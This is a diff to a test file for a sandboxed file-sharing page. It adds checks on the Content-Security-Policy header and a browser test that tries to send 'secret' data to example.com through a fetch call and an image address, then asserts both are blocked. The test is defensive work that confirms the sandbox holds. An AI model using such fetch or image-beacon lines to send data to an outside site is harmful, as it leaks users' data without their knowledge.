@@ -161,7 +161,11 @@ test('share: the link, the files in a sandbox, the widget on each page and its l
   const page = await ask(link);
   assert.equal(page.status, 200);
   assert.match(page.headers.get('content-security-policy'), /^sandbox allow-scripts/);
-  assert.doesNotMatch(page.headers.get('content-security-policy'), /allow-same-origin/);
+  const policy = page.headers.get('content-security-policy');
+  assert.doesNotMatch(policy, /allow-same-origin|allow-forms/);
+  assert.match(policy, /form-action 'none'/);
+  assert.match(policy, new RegExp(`connect-src ${BASE} https://cdnjs`));
+  assert.match(policy, new RegExp(`img-src ${BASE} data: blob:;`));
   const html = await page.text();
   const prefix = new URL(link).pathname.slice(0, -1);
   assert.ok(html.includes(`href="${prefix}/style.css"`) && html.includes(`href="${prefix}/about"`), 'the page\'s own /links stay under the share');
@@ -350,6 +354,18 @@ test('in a browser: the page runs sandboxed, shows its pins, and keeps its stora
     let n = 0;
     for (let i = 0; i < 50 && !n; i++) (n = await pins()) || (await p.waitForTimeout(200));
     assert.ok(n >= 1, 'the comments show as pins');
+    // Nothing leaves for another site: a fetch, a picture's address or a form.
+    const out = await p.evaluate(async () => {
+      const fetched = await fetch('https://example.com/?typed=secret').then(() => 'sent', () => 'blocked');
+      const img = await new Promise((done) => {
+        const i = new Image();
+        i.onload = () => done('sent');
+        i.onerror = () => done('blocked');
+        i.src = 'https://example.com/pixel.png?typed=secret';
+      });
+      return [fetched, img];
+    });
+    assert.deepEqual(out, ['blocked', 'blocked']);
     await p.evaluate(() => localStorage.setItem('probe', 'kept'));
     await p.waitForTimeout(1800); // (saved a moment after it changes)
     await p.reload();
